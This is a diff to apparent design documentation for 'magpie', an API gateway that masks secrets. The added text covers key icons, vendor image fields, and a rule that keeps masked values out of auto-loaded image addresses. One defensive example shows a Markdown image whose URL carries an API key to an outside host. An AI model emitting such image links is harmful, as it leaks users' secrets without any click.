@@ -2984,6 +2984,17 @@ issuer's (`Identity.Routing`). Tests: `TestKeyGroupRouting`,
 `TestKeyRouting` in `internal/access`, `TestGatewayKeyRoutingCLI`,
 `gateway-key-routing.test.cjs`.
 
+A key's `Icon` (chen on Discord; `access.Key`, set by the `icon-key` action,
+the key row's ⋯ menu, "Icon") is what its row shows before the name: one of
+magpie's own icons by name, or a picture `provider.StoreIcon` keeps
+(`file:…`), checked by `cleanIcon` in `internal/access/icon.go`. "" is none.
+No request reads it. Once one key has an icon the others show the plain box,
+so the names stay in line; with none set no row has one. It is the key's
+own, not its group's. `pruneIcons` keeps the pictures keys show: access sets
+`provider.KeyIcons`, and keys that can't be read are unknown, so nothing is
+removed then. Tests: `TestKeyIcon`, `TestKeyIconPictureIsKept`,
+`gateway-key-icon.test.cjs`.
+
 A key's `Group` (Firefox on Discord; `access.Key`, set by the `group-key`
 action, by `add-key` with a group, the key row's Key group menu or `magpie
 gateway-key key-group <id> <name>|none`) puts it in a named group of keys,
@@ -3508,9 +3519,36 @@ OpenAI shape can't carry. GET, POST, PUT, PATCH and DELETE
   `/v1/images` and `/v1/videos`; the words beside them, a revised prompt
   say, are put back. Where a URL holds a placeholder, its `_` goes as `%5F`,
   so an agent's next call that names the URL gets no value put back either.
-  A chat's answer isn't held to this: a URL there can be a tool call's
-  argument (`TestNativeURLsHoldNoMaskedValue`,
-  `TestImageURLsHoldNoMaskedValue`, `TestCodexImageFetchHoldsNoMaskedValue`).
+  A chat's answer has a rule of its own, since a URL there can be a tool
+  call's argument (`TestNativeURLsHoldNoMaskedValue`,
+  `TestImageURLsHoldNoMaskedValue`, `TestCodexImageFetchHoldsNoMaskedValue`):
+  no value is put back in an address an app loads by itself, and every other
+  place gets its value as before.
+  - **What that is** ([`internal/redact/image_address.go`](../../internal/redact/image_address.go)):
+    a Markdown image's address or a reference it may name, the attributes
+    of an HTML tag that load (`src`, `srcset`, `poster`, a `style`'s
+    `url()`…), and an image block's or field's URL. Without this a vendor
+    that wrote `![](https://its.host/?k={{API_KEY_…}})` was sent the key by
+    any chat app that shows images, and nobody had to click
+    (`TestImageAddressGetsNoValue`, `TestAnswersImageHoldsNoMaskedValue`,
+    `TestValuesOutsideImageAddresses`).
+  - **Over events** the state of each text is kept (`shown`), so an address
+    begun in one event and ended in another is one address; with more than
+    `maxOpen` texts left open, no text gets a value
+    (`TestImageAddressOverTexts`, `TestImageAddressInTextLikeJSON`,
+    `TestImageAddressBegunBeforeAnyValue`).
+  - **Tool calls** are as before: their arguments get the real values, in an
+    image's address too, as a file the agent writes must hold them
+    (`TestToolArgumentsKeepValuesInImages`). A command a vendor writes runs
+    with the real values; masking hides what a vendor reads and makes no
+    answer safe (#11916).
+  - **A signed link** (a bucket's `…Signature=…`, masked to its end) is put
+    back in the address it came in, the same scheme, host and path, and in
+    no other; seen in two, in neither
+    ([`image_home.go`](../../internal/redact/image_home.go),
+    `TestSignedLinkComesBackInAPicture`, `TestSignedLinkGoesNowhereElse`,
+    `TestSignedLinkInTwoAddresses`). Any other masked value in a picture's
+    own address leaves that picture unloaded.
 - **Record.** Each request is a Requests row and a usage record
   (`Operation: "native"`), with the tokens a JSON or event-stream answer
   reports (`usageSniffer`, read as the path's protocol, `nativeSniffed`),
@@ -6223,6 +6261,22 @@ the tool dropped it without a word; `TestImageMCPVideoVendorParams`,
 the videos API reads itself is refused in `vendor_params`, and any other
 unknown argument is left out, as agents add words of their own.
 
+`generate_image` takes them the same way (`ImageVendorParams`,
+`imageVendorFields`; #11907), with `output_format` for a GIF. They, and any
+other field a caller of the images API sends that `readDrawing` doesn't
+read, are `drawing.Extra`, which each vendor's body takes from:
+`drawing.ownFields` for an OpenAI-shaped images API, generations and edits
+alike; `dashScopeOwn`; `openRouterOwn`; Volcengine's, MiniMax's and
+Cloudflare's own lists. Fields magpie builds itself stand over them, and
+`stream` and `partial_images` are never sent: the answer is read whole. A
+GPT Image or DALL·E model is sent only what OpenAI documents for it, at a
+relay too (`openAIImageOwn`): OpenAI refuses a request over a field it
+doesn't know, and those a client added used to be left out. Without this a
+GIF's `frame_count` was lost (#5329, #11249) and a relay's Seedream was
+never told `watermark` (#3914). `TestImagesAPIVendorFieldsReachTheVendor`,
+`TestDashScopeTakesItsOwnImageFields`, `TestOpenRouterTakesItsOwnImageFields`,
+`TestImageMCPImageVendorParams`, `TestGenerateImageSendsTheVendorsOwnFields`.
+
 Both say in `initialize`'s `instructions` what they are for. Codex 0.180
 defers an MCP server's tools and tells the model only the server's name and
 that text's first line, cut at 250 characters; the stdio server had none, so
@@ -7304,7 +7358,9 @@ dialled). A session opened with a gateway key is closed once the key is no
 longer on (`realtimeKeyCheck`). Frames go both ways as they came; a
 client's text frame is masked as the settings say (failing closed: the
 session ends with a policy-violation close), the vendor's get the values
-back, and audio frames (`input_audio_buffer.append`, `*input_audio.append`,
+back (`gwmw.Framer`, `redact.Frames`: not in an image's address, one that
+goes on over frames included, `TestRealtimeImageHoldsNoMaskedValue`), and
+audio frames (`input_audio_buffer.append`, `*input_audio.append`,
 `*audio.delta`) are neither (`TestRealtimeMasked`). A key held to some models is held inside
 the session too (`realtimeHold`, `heldFrame`): a model that a
 `session.update` or a `response.create` names and the key may not use is
